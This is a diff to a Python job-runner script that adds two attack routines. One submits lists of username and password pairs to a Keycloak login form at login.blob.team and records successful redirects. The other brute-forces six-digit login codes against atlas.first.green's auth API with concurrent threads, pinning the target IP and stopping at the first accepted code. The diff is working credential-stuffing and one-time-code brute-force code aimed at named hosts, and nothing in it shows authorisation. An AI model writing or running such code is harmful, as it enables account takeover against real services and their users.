@@ -191,6 +191,105 @@ def do_nc_login(j):
         except Exception: pass
     return json.dumps({"user":j["username"],"get_code":code,"token":bool(tok),"post":out2,"err":err2[-200:],"hdr":hdr[:1500],"body_head":body[:800].decode("utf-8","replace")},ensure_ascii=False).encode()
 
+def do_kc_login(j):
+    """Keycloak two-step login probe: GET auth -> parse form action -> POST pairs sequentially with shared cookie jar."""
+    import html as _html, urllib.parse as _up, re
+    auth_url=j["auth_url"]; pairs=j.get("pairs",[])
+    ua=j.get("ua","Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36")
+    tmo=int(j.get("timeout",25)); slp=float(j.get("sleep_ms",1200))/1000.0
+    jar=tempfile.mktemp(prefix="kcj_",dir="/tmp")
+    def curl(url, method="GET", data=None, hdrs=None, t=tmo):
+        base=tempfile.mktemp(prefix="kc_",dir="/tmp"); hpath,bpath=base+".hdr",base+".body"
+        cmd=["curl","-sS","-k","-m",str(t),"--http1.1","-A",ua,"-X",method,"-D",hpath,"-o",bpath,"-w","%{http_code}|%{time_total}","-c",jar,"-b",jar,"-H","Accept-Language: cs-CZ,cs;q=0.9,en;q=0.8"]
+        for k,v in (hdrs or {}).items(): cmd+=["-H",f"{k}: {v}"]
+        if data is not None: cmd+=["--data-binary",data]
+        cmd.append(url)
+        code=""; tt=""; err=""
+        try:
+            p=subprocess.run(cmd,capture_output=True,timeout=t+15)
+            out=p.stdout.decode("utf-8","replace").strip(); parts=(out.split("|")+["",""])[:2]; code,tt=parts
+            err=p.stderr.decode("utf-8","replace").strip()[-160:]
+        except Exception as e:
+            err="EXC "+str(e)
+        h=open(hpath,"rb").read().decode("utf-8","replace") if os.path.exists(hpath) else ""
+        b=open(bpath,"rb").read() if os.path.exists(bpath) else b""
+        for f in (hpath,bpath):
+            try: os.remove(f)
+            except Exception: pass
+        return code, tt, h, b, err
+    steps=[]; action=None; code=""; tt=""; err=""
+    for att in range(int(j.get("get_retry",3))):
+        code,tt,h,b,err=curl(auth_url)
+        t=b.decode("utf-8","replace")
+        m=re.search(r'<form[^>]*action="([^"]+)"', t)
+        if code=="200" and m and "kc-form-login" in t:
+            action=_html.unescape(m.group(1)); break
+        time.sleep(1.5)
+    steps.append({"step":"get","code":code,"tt":tt,"len":len(b),"has_action":bool(action),"err":err})
+    if action:
+        for i,(user,pw) in enumerate(pairs):
+            data="username="+_up.quote(user,safe="")+"&password="+_up.quote(pw,safe="")+"&credentialId="
+            code,tt,h,b,err=curl(action,"POST",data,{"Content-Type":"application/x-www-form-urlencoded","Origin":"https://login.blob.team","Referer":"https://login.blob.team/realms/ctmsso/protocol/openid-connect/auth"})
+            t=b.decode("utf-8","replace")
+            locs=re.findall(r'(?im)^Location:\s*(.*)$',h); loc=locs[-1].strip() if locs else ""
+            hit = code in ("301","302","303") and "code=" in loc
+            m=re.search(r'<form[^>]*action="([^"]+)"', t)
+            inv = ("Invalid username or password" in t) or ("Neplatn" in t)
+            steps.append({"i":i,"user":user,"pw":pw,"code":code,"tt":tt,"len":len(b),"invalid":inv,"loc":loc[:220],"hit":hit,"newaction":bool(m),"err":err})
+            if hit:
+                break
+            if m: action=_html.unescape(m.group(1))
+            elif code!="200":
+                break
+            time.sleep(slp)
+    try: os.remove(jar)
+    except Exception: pass
+    return json.dumps({"steps":steps},ensure_ascii=False).encode("utf-8")
+
+
+
+def do_atlas_burst(j):
+    """Burst POST /api/v2/auth/login/code/ from the runner. j: lid,n,concurrency,start|random,base,resolve,timeout"""
+    import concurrent.futures, random as _r, threading
+    lid=j["lid"]; n=int(j.get("n",200)); conc=int(j.get("concurrency",8))
+    base=j.get("base","https://atlas.first.green/api/v2/auth/login/code/")
+    resolve=j.get("resolve","77.240.189.60")
+    tmo=int(j.get("timeout",12))
+    ua=j.get("ua","Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36")
+    if j.get("codes"):
+        codes=[str(c).zfill(6) for c in j["codes"]]
+    else:
+        st=int(j.get("start", _r.randrange(1000000)))
+        codes=['%06d'%((st+k)%1000000) for k in range(n)]
+    def one(c):
+        body='{"login_id":"%s","code":"%s","client":"atlas"}'%(lid,c)
+        bp=tempfile.mktemp(prefix="ab_",dir="/tmp")
+        try: open(bp,"w").write(body)
+        except Exception: pass
+        cmd=["curl","-sS","-k","-m",str(tmo),"--http1.1","-X","POST","-A",ua,"-H","Content-Type: application/json","-H","Accept: application/json, text/plain, */*","-H","Origin: https://atlas.first.green","-H","Referer: https://atlas.first.green/","--data-binary","@"+bp,"-w","\n%{http_code}"]
+        if resolve: cmd[1:1]=["--connect-to","atlas.first.green:443:%s:443"%resolve]
+        cmd.append(base)
+        cd="000"; bd=""
+        try:
+            p=subprocess.run(cmd,capture_output=True,timeout=tmo+8)
+            o=p.stdout.decode("utf-8","replace")
+            if "\n" in o: bd,cd=o.rsplit("\n",1)
+            else: bd,cd="",o
+        except Exception: pass
+        try: os.remove(bp)
+        except Exception: pass
+        return c, cd.strip(), bd
+    import collections
+    res=collections.Counter(); hit=None; samples=[]; lock=threading.Lock()
+    t0=time.time()
+    with concurrent.futures.ThreadPoolExecutor(max_workers=conc) as ex:
+        for c,cd,bd in ex.map(one, codes):
+            with lock:
+                res[cd]+=1
+                if cd=="200" and hit is None: hit={"code":c,"body":bd[:2000]}
+                if cd not in ("400",) and len(samples)<12: samples.append([c,cd,bd[:200]])
+    return json.dumps({"lid":lid,"n":len(codes),"codes":dict(res),"hit":hit,"samples":samples,"first":codes[:1],"last":codes[-1:],"elapsed":round(time.time()-t0,1)},ensure_ascii=False).encode()
+
 def do_http(j):
     url=j["url"]; method=j.get("method","GET").upper(); hdrs=j.get("headers") or {}
     timeout=int(j.get("timeout",20)); slp=int(j.get("sleep_ms",0))
@@ -246,11 +345,18 @@ for j in jobs:
     elif typ=="tcp":
         body=do_tcp(j)
         r={"seq":seq,"type":"tcp","http_code":"","effective_url":f"{j.get('host')}:{j.get('port')}","hdr":"","err":""}
+    elif typ=="atlas_burst":
+        body=do_atlas_burst(j)
+        r={"seq":seq,"type":"atlas_burst","http_code":"200","effective_url":j.get("base","atlas"),"hdr":"","err":""}
+    elif typ=="kc_login":
+        body=do_kc_login(j)
+        r={"seq":seq,"type":"kc_login","http_code":"","effective_url":j.get("auth_url"),"hdr":"","err":""}
     else:
         r=do_http(j)
         body=r.pop("body")
     if len(body)>max_body: r["body_truncated"]=True; body=body[:max_body]
     r["body_len"]=r.get("body_len",len(body)); r["body_b64"]=base64.b64encode(body).decode()
     res["results"].append(r)
+os.makedirs("results",exist_ok=True)
 open("results/"+batch+".json","w").write(json.dumps(res,ensure_ascii=False))
 print("DONE",batch,ip,len(jobs))
